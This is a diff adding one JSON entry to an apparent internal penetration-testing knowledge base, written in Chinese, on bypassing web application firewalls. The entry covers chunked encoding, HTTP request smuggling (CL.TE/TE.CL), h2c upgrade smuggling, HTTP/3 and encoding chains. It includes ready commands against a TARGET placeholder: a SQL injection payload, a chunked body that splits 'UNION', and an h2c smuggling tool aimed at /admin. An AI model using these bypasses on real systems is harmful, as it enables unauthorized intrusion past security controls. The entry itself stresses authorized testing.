@@ -1,0 +1,27 @@
+{
+  "id": "kb040",
+  "title": "协议与编码层 WAF 绕过：chunked、HTTP 走私、H2C、编码链（判据）",
+  "description": "应用层变形被拦干净、或怀疑前后端对请求边界解析不一致时查这条，判断该走分块、走私、h2c 还是多重编码",
+  "detail": "分块传输优先试，因为 WAF 常不重组分块而后端会完整解析：把关键字切成多块，块长写对即可。变形还有大小写混写、块扩展参数、重复 Transfer-Encoding、以及 Content-Length 与 Transfer-Encoding 同时出现造成的解析分歧——前端与后端各取一个头就是请求走私，CL.TE 与 TE.CL 两种构造分别对应前端信长度、后端信分块和反过来。H2C 走升级通道：发 Upgrade: h2c 与 HTTP2-Settings，返回 101 说明反代允许明文 HTTP/2 升级，可绕开只在 HTTP/1.1 上生效的规则；HTTP/3 走 UDP，多数 WAF 不解析，目标同时支持 H3 时是盲区。编码链按后端解码次数定：WAF 解一层、后端再解一层就用双重编码，三重编码对应三层解码；Unicode 全角与数学粗体依赖后端规范化；MySQL 侧可用十六进制字面量、CHAR() 拼接、内联注释 /*!50000*/ 与版本条件注释。关键字变形与协议变形要分开评估：变形只骗过规则，走私改的是请求边界，后者对同域所有路径同时生效，命中一次就能复用。验证走私必须在授权范围内，且不做会污染他人会话的构造。",
+  "commands": [
+    "curl -sS --http1.1 -o /dev/null -w '%{http_code}\\n' -H 'Upgrade: h2c' -H 'Connection: Upgrade, HTTP2-Settings' -H 'HTTP2-Settings: AAMAAABkAAQCAAAAAAIAAAAA' https://TARGET/",
+    "python3 h2csmuggler.py -x https://TARGET http://TARGET/admin",
+    "curl -sS --http3 -o /dev/null -w '%{http_code}\\n' \"https://TARGET/api?id=1'%20OR%201=1--\"",
+    "curl -sS -o /dev/null -w '%{http_code}\\n' -H 'Content-Type: application/x-www-form-urlencoded' --data-binary $'3\\r\\nid=\\r\\n4\\r\\n1 UN\\r\\n3\\r\\nION\\r\\n0\\r\\n\\r\\n' https://TARGET/vuln.php"
+  ],
+  "tags": [
+    "waf",
+    "bypass",
+    "chunked",
+    "smuggling",
+    "h2c",
+    "http3",
+    "encoding",
+    "sql"
+  ],
+  "source": "内部 WAF 绕过知识库（2026-05 进化版）",
+  "source_refs": [
+    "KB_WAF_Bypass_Evolution.md 第 2、3、4、15 章"
+  ],
+  "applicability": "需要目标链路上存在反代或 CDN 才成立；直连后端且单一解析实现时不适用，走私构造在没有明确授权时不可实测"
+}
